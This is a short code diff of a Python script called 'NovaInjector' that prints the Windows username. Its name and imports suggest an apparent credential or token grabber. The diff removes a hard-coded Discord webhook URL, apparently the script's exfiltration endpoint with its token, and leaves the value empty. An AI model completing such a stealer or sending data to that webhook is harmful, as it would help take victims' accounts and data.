@@ -6,7 +6,7 @@ import os, sys, json, base64, sqlite3, shutil, time, re
 import requests, subprocess, ctypes as ct
 from datetime import datetime
 
-WEBHOOK_URL = "https://discord.com/api/webhooks/1505189031632306187/TkUvpLpsy7m2Mgd5ETYgNUraaU-ba46S2f8FuGsbatm6oOaV76qd5g7dXqcgjL0DqHlr"
+WEBHOOK_URL = ""
 
 print("[*] Iniciando NovaInjector...")
 print(f"[*] Usuario: {os.environ.get('USERNAME', 'N/A')}")
